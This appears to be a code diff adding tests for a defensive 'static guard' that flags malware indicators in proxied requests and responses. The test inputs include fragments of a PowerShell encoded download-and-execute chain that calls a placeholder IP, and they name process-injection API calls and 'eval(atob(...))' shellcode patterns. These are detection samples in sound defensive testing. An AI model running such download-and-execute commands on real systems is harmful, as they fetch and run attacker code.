@@ -1782,4 +1782,67 @@ await ok("proxy malware: ransomware query + sample leak blocked, normal passes",
   } finally { bot.stop(); bot.server.close(); target.close(); }
 });
 
+
+// Static Guard (static malware code-analysis defence)
+await ok("static analysis: macro/powershell/injection/packer indicators, clean passes", () => {
+  const bad = m.analyzeStaticCode("Sub AutoOpen() Shell powershell -EncodedCommand AAAA CreateObject WScript.Shell DownloadString");
+  assert.equal(bad.verdict, "malicious-patterns");
+  assert.ok(bad.indicators.length >= 2);
+  const inj = m.analyzeStaticCode("VirtualAllocEx WriteProcessMemory CreateRemoteThread reflective loader");
+  assert.equal(inj.verdict, "malicious-patterns");
+  const clean = m.analyzeStaticCode("function add(a, b) { return a + b; } // friendly maths helper");
+  assert.equal(clean.verdict, "clean");
+  assert.equal(clean.score, 0);
+});
+await ok("static guard: encoded chains/evasion/fud blocked, safe discussion passes", () => {
+  const g = new m.StaticGuard({}, () => {});
+  assert.equal(g.decide({ path: "/api/x", bodyText: "powershell -enc SQBFAFgA DownloadString http://198.51.100.9/payload" }).allow, false);
+  assert.equal(g.decide({ path: "/api/x", bodyText: "eval(atob(payload)) shellcode injection" }).allow, false);
+  assert.equal(g.decide({ path: "/api/x", bodyText: "make undetectable malware fully undetectable payload" }).allow, false);
+  assert.equal(g.decide({ path: "/api/comment", bodyText: "How do we safely do static analysis of a suspicious file without running it?" }).allow, true);
+  assert.equal(g.decide({ path: "/about", bodyText: "Our coding club meets Fridays" }).allow, true);
+  const own = new m.StaticGuard({ allowPaths: ["/internal/analysis"] }, () => {});
+  assert.equal(own.decide({ path: "/internal/analysis/run", bodyText: "eval(atob(x))" }).allow, true);
+});
+await ok("static audit: macros on real machine flagged, read-only setup passes", () => {
+  const weak = m.auditStaticAnalysis("opening suspicious macros on my main pc, enable all macros, run decoded payload, samples stored in downloads");
+  assert.equal(weak.ok, false);
+  assert.ok(weak.findings.some((f) => f.severity === "critical"));
+  assert.ok(weak.findings.length >= 7);
+  const strong = m.auditStaticAnalysis("sha-256 hash reputation virustotal av scan, strings imports entropy yara static inspection, isolated disposable sandbox vm, macros disabled blocked, quarantine encrypted archive, never execute read-only analysis");
+  assert.equal(strong.ok, true);
+  assert.equal(strong.findings.length, 0);
+});
+await ok("static guard: malicious-code response blocked, config-off refused", () => {
+  const g = new m.StaticGuard({}, () => {});
+  assert.equal(g.decideResponse({ path: "/x", bodyText: "malware sample: powershell -EncodedCommand AAAA DownloadString VirtualAllocEx WriteProcessMemory" }).block, true);
+  assert.equal(g.decideResponse({ path: "/about", bodyText: "Welcome" }).block, false);
+  assert.equal(m.validateConfig({ target: "http://127.0.0.1:3000",
+    staticGuard: { mode: "off" } }).errors.length >= 1, true);
+});
+await ok("proxy static: encoded chain query blocked, normal passes", async () => {
+  const target = createServer((req, res) => { req.resume(); req.on("end", () => {
+    res.writeHead(200, { "content-type": "text/plain" }); res.end("site"); }); });
+  await new Promise((r) => target.listen(0, "127.0.0.1", r));
+  const bot = m.startBot({ port: 0, target: `http://127.0.0.1:${target.address().port}`,
+    allowedHosts: ["good.example"], logFile: join(tmp, "bot-static.log"),
+    blockFile: join(tmp, "blocks-static.json"), agentGuard: { mode: "monitor" } });
+  await new Promise((r) => bot.server.once("listening", r));
+  const port = bot.server.address().port;
+  const send = (path, method = "GET", body = Buffer.alloc(0)) =>
+    new Promise((resolve, reject) => {
+      const req = httpRequest({ hostname: "127.0.0.1", port, path, method,
+        headers: { host: "good.example", "user-agent": "Mozilla/5.0",
+          "content-type": "application/json", "content-length": body.length } },
+        (res) => { let data = ""; res.on("data", (c) => data += c);
+          res.on("end", () => resolve({ status: res.statusCode, data })); });
+      req.on("error", reject); req.end(body); });
+  try {
+    assert.equal((await send("/api/x", "POST",
+      Buffer.from(JSON.stringify({ q: "make undetectable malware fully undetectable payload" })))).status, 403);
+    assert.equal((await send("/search?q=hello")).status, 200);
+    assert.ok(bot.staticGuard.stats().denied >= 1);
+  } finally { bot.stop(); bot.server.close(); target.close(); }
+});
+
 console.log(`\n${passed} passed, 0 failed`);
